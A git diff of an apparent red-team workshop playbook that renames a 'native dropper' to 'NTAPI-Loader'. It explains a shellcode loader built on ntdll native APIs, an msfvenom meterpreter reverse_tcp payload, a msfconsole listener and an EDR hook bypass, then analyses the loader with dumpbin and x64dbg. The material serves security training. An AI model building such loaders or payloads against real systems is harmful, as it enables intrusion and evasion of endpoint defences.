@@ -1,5 +1,5 @@
-## Exercise: Native Dropper
-In this exercise we will make the first modification to the Win32 dropper, replacing the Windows APIs (kernel32.dll) with **native APIs** also called **native functions** (ntdll.dll). We will create a dropper based on native APIs and call it **native dropper**.
+## Exercise: NTAPI-Loader
+In this exercise we will make the first modification to the Win32-API loader, replacing the Windows APIs (kernel32.dll) with **native APIs** also called **native functions** (ntdll.dll). We will create a shellcode loader based on native APIs and call it **NTAPI-Loader**.
 <details>
      
 ![01](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/662ae858-97bc-40f5-8cb8-8f8f2077b554)
@@ -7,23 +7,23 @@ In this exercise we will make the first modification to the Win32 dropper, repla
 </details>
 
 ## Exercice tasks:
-### Build Native Dropper
+### Build NTAPI-Loader
 | Task Nr. | Task Description |
 | :---:    | ---              |
-| 1         | Download the native dropper poc from the Code section of this chapter.                 |
+| 1         | Download the NTAPI-Loader poc from the Code section of this chapter.                 |
 | 2         | The code in the poc is partially complete. Following the instructions in this playbook, you need to finish the part where the four native functions are loaded from ntdll.dll by using ``GetProcAddress``                 |
 | 3         | Then create x64 meterpreter shellcode, copy it into the poc and compile it.                 |
 | 4         | Create and run a staged x64 meterpreter listener using msfconsole.                 |
 | 5         | Run your compiled .exe and check that a stable command and control channel opens.                  |
 
-### Analyse Native Dropper
+### Analyse NTAPI-Loader
 | Task Nr. | Task Description |
 | :---:    | ---              |
-| 6         | Use the Visual Studio **dumpbin** tool to analyse the native dropper. Are any Win32 APIs being imported from kernel32.dll? Is the result what you expected?                   |
-| 7         | Use **x64dbg** to debug or analyse the dropper. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li><li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected? </li></ul>                 |
+| 6         | Use the Visual Studio **dumpbin** tool to analyse the NTAPI-Loader. Are any Win32 APIs being imported from kernel32.dll? Is the result what you expected?                   |
+| 7         | Use **x64dbg** to debug or analyse the NTAPI-Loader. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li><li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected? </li></ul>                 |
 
 ## Visual Studio
-You can download the poc from the code section of this chapter. In this poc, the four Win32 APIs from the Win32 dropper are replaced with the corresponding native functions.
+You can download the poc from the code section of this chapter. In this poc, the four Win32 APIs from the Win32-API loader are replaced with the corresponding native functions.
 - Memory allocation, ``VirtualAlloc`` is replaced by **``NtAllocateVirtualMemory``**.
 - Write shellcode to memory, ``WriteProcessMemory`` is replaced by **``NtWriteVirtualMemory``**.
 - Shellcode execution, ``CreateThread`` is replaced by **``NtCreateThreadEx``**.
@@ -32,9 +32,9 @@ You can download the poc from the code section of this chapter. In this poc, the
     
 </details>
 
-A few words about the functionality of the native dropper code. Unlike the Windows APIs, most native APIs are not officially or partially documented by Microsoft and are therefore not intended for Windows OS developers. In the case of the Win32 dropper from the previous chapter, we don't need to worry about manually implementing function structures, or how to handle transitions from Win32 APIs to native APIs, etc. This is because the Windows headers like ``Windows.h`` have already implemented all the functionality and provide us with the functionality by using the Win32 APIs. If we use the native APIs directly, without the help of the Win32 APIs, it is a bit more complicated and additional code has to be used in the native dropper. The reason for this is that the Windows headers or libraries do not support the direct use of native functions, so we have to implement the required code manually. Which means to be able to use native funtions in the native dropper we have to get the memory address of each native function from ntdll.dll at runtime. 
+A few words about the functionality of the NTAPI-Loader code. Unlike the Windows APIs, most native APIs are not officially or partially documented by Microsoft and are therefore not intended for Windows OS developers. In the case of the Win32-API loader from the previous chapter, we don't need to worry about manually implementing function structures, or how to handle transitions from Win32 APIs to native APIs, etc. This is because the Windows headers like ``Windows.h`` have already implemented all the functionality and provide us with the functionality by using the Win32 APIs. If we use the native APIs directly, without the help of the Win32 APIs, it is a bit more complicated and additional code has to be used in the NTAPI-Loader. The reason for this is that the Windows headers or libraries do not support the direct use of native functions, so we have to implement the required code manually. Which means to be able to use native funtions in the NTAPI-Loader we have to get the memory address of each native function from ntdll.dll at runtime. 
 
-First we need to define the function pointers for all the native functions we need. For example, ``typedef NTSTATUS(WINAPI* PNTALLOCATEVIRTUALMEMORY)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);`` creates a new type ``PNTALLOCATEVIRTUALMEMORY`` which is a function pointer of type ``NTSTATUS``. In general, a function pointer is a type of pointer that points to a function instead of a data value or an array. It holds the memory address of a function, and using this pointer, we can call the function. This part is already fully implemented in the native dropper poc.
+First we need to define the function pointers for all the native functions we need. For example, ``typedef NTSTATUS(WINAPI* PNTALLOCATEVIRTUALMEMORY)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);`` creates a new type ``PNTALLOCATEVIRTUALMEMORY`` which is a function pointer of type ``NTSTATUS``. In general, a function pointer is a type of pointer that points to a function instead of a data value or an array. It holds the memory address of a function, and using this pointer, we can call the function. This part is already fully implemented in the NTAPI-Loader poc.
 <details>
     
  ```C
@@ -49,10 +49,10 @@ typedef NTSTATUS(NTAPI* PNTWAITFORSINGLEOBJECT)(HANDLE, BOOLEAN, PLARGE_INTEGER)
  
 The second step is to get the memory address of each native function from ntdll.dll at runtime. So we use ``GetModuleHandleA`` to open a handle to ntdll.dll in memory. Then we pass the handle and the name e.g. ``NtAllocateVirtualMemory`` to ``GetProcAddress`` to get a pointer to the native function e.g. ``NtAllocateVirtualMemory`` in ntdll.dll. Next we cast this function pointer to the type ``PNTALLOCATEVIRTUALMEMORY`` and assign or store the resulting function pointer to the corresponding variable, e.g. ``NtAllocateVirtualMemory``. 
 
-In simple words, ``NtAllocateVirtualMemory`` is declared as a function pointer of type ``PNTALLOCATEVIRTUALMEMORY`` and it holds the memory address of the ``NtAllocateVirtualMemory`` function as it is loaded into the current process from ntdll.dll. So when we call NtAllocateVirtualMemory in the native dropper code, we are actually calling the function from ntdll.dll at the memory address stored in the NtAllocateVirtualMemory function pointer.
+In simple words, ``NtAllocateVirtualMemory`` is declared as a function pointer of type ``PNTALLOCATEVIRTUALMEMORY`` and it holds the memory address of the ``NtAllocateVirtualMemory`` function as it is loaded into the current process from ntdll.dll. So when we call NtAllocateVirtualMemory in the NTAPI-Loader code, we are actually calling the function from ntdll.dll at the memory address stored in the NtAllocateVirtualMemory function pointer.
 
 #### Task
-This **code part is not finished** and **must be completed by the workshop attendee**. In the native dropper poc you will see, that the code for the native function ``NtAllocateVirtualMemory`` is already written and based on that schema you have to complete it for the other three native functions ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
+This **code part is not finished** and **must be completed by the workshop attendee**. In the NTAPI-Loader poc you will see, that the code for the native function ``NtAllocateVirtualMemory`` is already written and based on that schema you have to complete it for the other three native functions ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
 <details>
     
 ```C
@@ -65,7 +65,7 @@ This **code part is not finished** and **must be completed by the workshop atten
 
 <details>
     <summary>Solution</summary>
-If it was at this time not possible for you to complete the code for the three missing native functions, you can use the following code and copy it into the native dropper poc. 
+If it was at this time not possible for you to complete the code for the three missing native functions, you can use the following code and copy it into the NTAPI-Loader poc. 
 
 ```C
 // Here we load the native API functions from ntdll.dll using GetProcAddress, which retrieves the address of an exported function
@@ -78,7 +78,7 @@ If it was at this time not possible for you to complete the code for the three m
 
 </details>
     
-Shellcode declaration same as before in the Win32 dropper.
+Shellcode declaration same as before in the Win32-API loader.
 <details>
 
 ```C
@@ -158,7 +158,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Ka
 <img width="696" alt="02" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/f61ce8c6-06f2-4b02-bcc5-d401d6f157f4">
 </p>
 
-The shellcode can then be copied into the native dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
+The shellcode can then be copied into the NTAPI-Loader poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
 <p align="center">
 <img width="479" alt="03" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/9b89ca2e-ac2f-4ed5-8c0f-44e2cd23142b">
 </p>
@@ -167,7 +167,7 @@ The shellcode can then be copied into the native dropper poc by replacing the pl
 
 ## MSF-Listener
 #### Task
-Before we test the functionality of our native dropper, we need to create a listener within msfconsole.
+Before we test the functionality of our NTAPI-Loader, we need to create a listener within msfconsole.
 <details>
     
 **kali>**
@@ -189,7 +189,7 @@ run
 </details>
  
     
-Once the listener has been successfully started, you can run your compiled native dropper. If all goes well, you should see an incoming command and control session. 
+Once the listener has been successfully started, you can run your compiled NTAPI-Loader. If all goes well, you should see an incoming command and control session. 
 <details>
     
 <p align="center">
@@ -197,7 +197,7 @@ Once the listener has been successfully started, you can run your compiled nativ
 </details>
 
 
-## Dropper Analysis: Dumpbin
+## Loader Analysis: Dumpbin
 #### Task 
 The Visual Studio tool dumpbin can be used to check which Windows APIs are imported via ``kernel32.dll``. The following command can be used to check the imports. Which results do you expect?
      
@@ -213,7 +213,7 @@ dumpbin /imports medium_level.exe
 <details>
     <summary>Results</summary>
      
-Compared to the Win32 dropper, you can see that the native dropper **no longer imports** the Windows APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread``, and ``WaitForSingleObject`` from ``kernel32.dll``. This was expected and is correct.
+Compared to the Win32-API loader, you can see that the NTAPI-Loader **no longer imports** the Windows APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread``, and ``WaitForSingleObject`` from ``kernel32.dll``. This was expected and is correct.
      
 <p align="center">
 <img width="729" alt="06" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/1faed112-5c1f-4edf-a4d3-2ba5a7d2c43e">
@@ -222,10 +222,10 @@ Compared to the Win32 dropper, you can see that the native dropper **no longer i
 
      
      
-## Dropper Analysis: x64dbg
+## Loader Analysis: x64dbg
 #### Task
-The first step is to run your native dropper, check that the .exe is running and that a stable meterpreter C2 channel is open. 
-Then we open x64dbg and attach to the running process, note that if you open the native dropper directly in x64dbg you need to run the assembly first.
+The first step is to run your NTAPI-Loader, check that the .exe is running and that a stable meterpreter C2 channel is open. 
+Then we open x64dbg and attach to the running process, note that if you open the NTAPI-Loader directly in x64dbg you need to run the assembly first.
           
 <details>
 <p align="center">
@@ -238,16 +238,16 @@ Then we open x64dbg and attach to the running process, note that if you open the
 
 #### Task
 Then we want to check which APIs (Win32 or Native) or if the correct APIs are being imported and from which module or memory location. 
-Remember that no direct syscalls are used in the native dropper. What results do you expect?
+Remember that no direct syscalls are used in the NTAPI-Loader. What results do you expect?
      
 <details>
     <summary>Results</summary>
      
-Checking the imported symbols in our native dropper, we should see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are no longer imported from ``kernel32.dll``. So the result is the same as with dumpbin and seems to be valid.   
+Checking the imported symbols in our NTAPI-Loader, we should see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are no longer imported from ``kernel32.dll``. So the result is the same as with dumpbin and seems to be valid.   
      
 ![09](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/a05b41aa-ea19-4a2b-8306-3293d969c661)
      
-In the case of the native dropper, we want to directly access the native functions in ``ntdll.dll``. This is because the functions in ``ntdll.dll`` are not directly available through the standard Windows API headers and libraries. They have to be dynamically loaded at runtime. If we analyse the disassembled code of the native dropper (Follow in dissassembler), we can identify the code where for each of the four native functions ``GetModuleHandleA`` is used to open the handle to ``ntdll.dll``, pass the handle to ``GetProcAddress``, get the memory address of the native function e.g. ``NtAllocateVirtualMemory`` and store it into the respective function pointer.
+In the case of the NTAPI-Loader, we want to directly access the native functions in ``ntdll.dll``. This is because the functions in ``ntdll.dll`` are not directly available through the standard Windows API headers and libraries. They have to be dynamically loaded at runtime. If we analyse the disassembled code of the NTAPI-Loader (Follow in dissassembler), we can identify the code where for each of the four native functions ``GetModuleHandleA`` is used to open the handle to ``ntdll.dll``, pass the handle to ``GetProcAddress``, get the memory address of the native function e.g. ``NtAllocateVirtualMemory`` and store it into the respective function pointer.
      
 ![10](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/5c58727a-0c77-4911-b426-9e4edf1762ad)
 
@@ -270,9 +270,9 @@ Because the defined function pointers only hold the memory address of the respec
      
 </details>     
 
-## Summary: Native Dropper
+## Summary: NTAPI-Loader
 - We made the transition from high-level APIs to medium-level APIs, or from Windows APIs to native APIs.
 - But still no direct use of system calls
-- Syscall execution via native_dropper.exe -> ntdll.dll -> syscall
-- Dropper no longer imports Windows APIs from kernel32.dll
+- Syscall execution via NTAPI-Loader.exe -> ntdll.dll -> syscall
+- Loader no longer imports Windows APIs from kernel32.dll
 - In case of EDR would only hook kernel32.dll -> EDR could be bypassed in context of user mode hooks in kernel32.dll
